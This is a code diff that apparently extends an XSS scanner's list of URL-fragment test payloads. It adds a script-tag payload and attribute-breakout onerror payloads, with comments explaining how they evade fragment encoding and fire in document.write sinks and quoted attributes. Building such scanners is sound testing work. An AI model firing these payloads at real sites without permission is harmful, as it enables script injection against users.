@@ -15,8 +15,19 @@ from dataclasses import dataclass
 FRAGMENT_PAYLOADS = (
     "<img/src=x/onerror=alert({m})>",
     "<svg/onload=alert({m})>",
+    # document.write/writeln sinks DO execute an injected <script> (innerHTML sinks
+    # don't - there it simply won't fire, so this adds coverage without false hits).
+    # No spaces, so it survives the browser's fragment encoding intact.
+    "<script>alert({m})</script>",
     "<iframe/onload=alert({m})>",
     "<details/open/ontoggle=alert({m})>",
+    # attribute breakout: when the hash is inserted INTO a quoted attribute value
+    # (e.g. <img src='.../cloud{hash}.jpg'>), a full tag won't fire - close the
+    # quote and add an event handler instead. Slash separators dodge %20 encoding;
+    # a later quote in the template closes the handler (xss-game level3 shape).
+    "'/onerror='alert({m})",
+    '"/onerror="alert({m})',
+    "' onerror='alert({m})",
     "javascript:alert({m})",
 )
 
